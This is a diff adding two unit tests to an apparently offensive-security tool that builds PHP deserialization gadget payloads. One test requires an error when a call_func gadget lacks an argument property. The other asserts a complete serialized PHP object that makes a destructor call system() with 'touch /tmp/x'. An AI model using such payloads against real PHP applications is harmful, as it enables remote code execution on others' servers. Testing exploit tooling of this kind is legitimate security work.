@@ -7178,6 +7178,42 @@ def test_deserialize_gadgets_finds_method_call_chain_entry_point(tmp_path):
         build_payload(g, cmd="touch /tmp/x")
 
 
+def test_deserialize_gadgets_call_func_without_arg_prop_raises_instead_of_noop():
+    # Root cause (code-review finding, commit 0906f1e8): build_payload()'s call_func branch
+    # used to silently re-assign props = [(gadget.func_prop, "system")] a SECOND time when
+    # arg_prop == "" -- a no-op that never embedded the attacker's cmd anywhere in the
+    # serialized object, producing a payload that LOOKS like an exploit attempt but can never
+    # execute the attacker's command (call_user_func($this->func) with no second argument only
+    # ever invokes the zero-arg form of whatever callable func_prop names -- there's no way to
+    # smuggle cmd in). Same shape of bug as the already-correct method_call refusal: this must
+    # raise ValueError, not fabricate a non-functional object.
+    from binoracle.workflows.deserialize_gadgets import DeserializationGadget, build_payload
+    import pytest
+    g = DeserializationGadget(
+        class_name="Handler", namespace="", magic_method="__destruct",
+        gadget_type="call_func", file="x.php", line=1,
+        func_prop="callback", arg_prop="",  # <-- no separate argument property
+        visibility={"callback": "public"})
+    with pytest.raises(ValueError, match="call_func"):
+        build_payload(g, cmd="touch /tmp/x")
+
+
+def test_deserialize_gadgets_call_func_with_arg_prop_still_builds_real_payload():
+    # Negative control: when arg_prop IS present, call_func remains a genuine, fabricable
+    # exploit (call_user_func($this->func, $this->arg) -> system($cmd)) -- the fix must not
+    # regress the working shape of this gadget.
+    from binoracle.workflows.deserialize_gadgets import DeserializationGadget, build_payload
+    g = DeserializationGadget(
+        class_name="Handler", namespace="", magic_method="__destruct",
+        gadget_type="call_func", file="x.php", line=1,
+        func_prop="callback", arg_prop="arg",
+        visibility={"callback": "public", "arg": "public"})
+    s = build_payload(g, cmd="touch /tmp/x")
+    assert s == ('O:7:"Handler":2:{'
+                 's:8:"callback";s:6:"system";'
+                 's:3:"arg";s:12:"touch /tmp/x";}')
+
+
 def test_deserialize_gadgets_returns_none_without_gadget(tmp_path):
     from binoracle.workflows.deserialize_gadgets import find_file_write_gadget
     plugin_dir = tmp_path / "myplugin"
